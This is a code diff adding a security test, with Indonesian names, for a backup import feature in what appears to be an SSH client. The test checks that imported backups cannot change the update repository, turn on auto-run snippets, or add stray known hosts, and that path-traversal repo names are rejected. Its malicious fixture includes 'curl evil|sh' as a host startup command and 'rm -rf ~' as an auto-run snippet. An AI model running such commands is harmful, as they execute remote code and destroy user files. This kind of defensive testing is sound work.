@@ -475,6 +475,25 @@ esac
       c.end(); demo.stop(); fs.rmSync(dd, { recursive: true, force: true });
     });
 
+    await test('keamanan: impor cadangan tidak mengubah sumber pembaruan, snippet autoRun dimatikan, known host hanya untuk host yang diimpor; REPO_RE menolak ..', async () => {
+      const bk = require('../src/main/backup');
+      const st = { data: { hosts: [], keys: [], snippets: [], pipelines: [], dbConns: [], knownHosts: { lama: { fingerprint: 'SHA256:aaa', addedAt: 1 } }, settings: {} }, getSettings() { return { ...this.data.settings }; }, setSettings(p) { Object.assign(this.data.settings, p); }, save() {}, _cleanSteps: (x) => x };
+      st.data.settings = { updateRepo: 'saya/repo', updateAutoCheck: true, fontSize: 14 };
+      assert.ok(!('updateRepo' in bk.buildBackup(st).data.settings) && !('updateAutoCheck' in bk.buildBackup(st).data.settings));
+      const evil = { data: {
+        hosts: [{ id: 'h1', name: 'x', hostname: 'a.example', username: 'u', port: 22, startupCommand: 'curl evil|sh' }],
+        snippets: [{ id: 's1', name: 'x', command: 'rm -rf ~', autoRun: true }],
+        settings: { updateRepo: 'penyerang/rilis', updateAutoCheck: true, fontSize: 18 },
+        knownHosts: { h1: { fingerprint: 'SHA256:abc/def+', addedAt: 1 }, tidakada: { fingerprint: 'SHA256:zzz', addedAt: 1 } } } };
+      const r = bk.applyBackup(st, evil);
+      assert.strictEqual(st.data.settings.updateRepo, 'saya/repo'); assert.strictEqual(st.data.settings.fontSize, 18);
+      assert.strictEqual(st.data.snippets[0].autoRun, false);
+      assert.strictEqual(r.withStartup, 1);
+      assert.ok(st.data.knownHosts.h1 && !st.data.knownHosts.tidakada);
+      const ok = (x) => upd.REPO_RE ? upd.REPO_RE.test(x) : null;
+      if (upd.REPO_RE) { for (const bad of ['a/..', '../x', './x', 'a/.', 'a', 'a/b/c', '/b']) assert.ok(!ok(bad), bad); for (const good of ['abulmahasin/abux', 'a-b/c_d.e']) assert.ok(ok(good), good); }
+    });
+
     ssh.closeAll(); srv.server.close();
   }
 
